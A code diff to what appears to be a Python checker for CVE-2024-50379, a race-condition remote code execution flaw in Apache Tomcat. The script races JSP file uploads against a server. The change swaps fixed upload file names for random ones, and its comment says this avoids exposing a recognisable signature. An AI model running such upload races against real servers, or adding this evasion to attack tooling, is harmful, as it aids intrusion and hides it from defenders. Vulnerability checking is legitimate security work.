@@ -4,6 +4,7 @@
 """CVE-2024-50379：Apache Tomcat 条件竞争致远程代码执行漏洞检测。"""
 
 import logging
+import secrets
 import ssl
 from concurrent.futures import ThreadPoolExecutor, as_completed
 from urllib.parse import urlparse
@@ -21,10 +22,23 @@ logging.basicConfig(level=logging.INFO, format='%(message)s')
 logger = logging.getLogger()
 
 CVE_ID = "CVE-2024-50379"
-UPLOAD_NAMES = ("aa.Jsp", "bb.Jsp")   # 交替上传的 JSP 文件名
+UPLOAD_NAME_COUNT = 2                # 每轮竞争使用的随机上传文件名数量
 RACE_ROUNDS = 100                     # 每个协议下的竞争轮数
 MAX_WORKERS = 64                      # 并发请求线程上限
 REQUEST_TIMEOUT = 3                   # 单次请求超时时间（秒）
+
+
+def _generate_upload_names(count=UPLOAD_NAME_COUNT):
+    """
+    每次检测随机生成若干个 8 位十六进制文件名，避免固定文件名暴露特征。
+
+    参数:
+        count (int): 生成的文件名数量
+
+    返回:
+        tuple[str, ...]: 形如 1a2b3c4d.Jsp 的随机文件名
+    """
+    return tuple(f"{secrets.token_hex(4)}.Jsp" for _ in range(count))
 
 
 def _build_base_urls(url, config):
@@ -73,7 +87,8 @@ def _race_rounds(base_url, payload, headers_put, headers_get):
     返回:
         str | None: 成功访问到上传文件的 URL，未命中返回 None
     """
-    target_urls = [f"{base_url}/{name}" for name in UPLOAD_NAMES]
+    upload_names = _generate_upload_names()
+    target_urls = [f"{base_url}/{name}" for name in upload_names]
 
     def do_put(target):
         try:
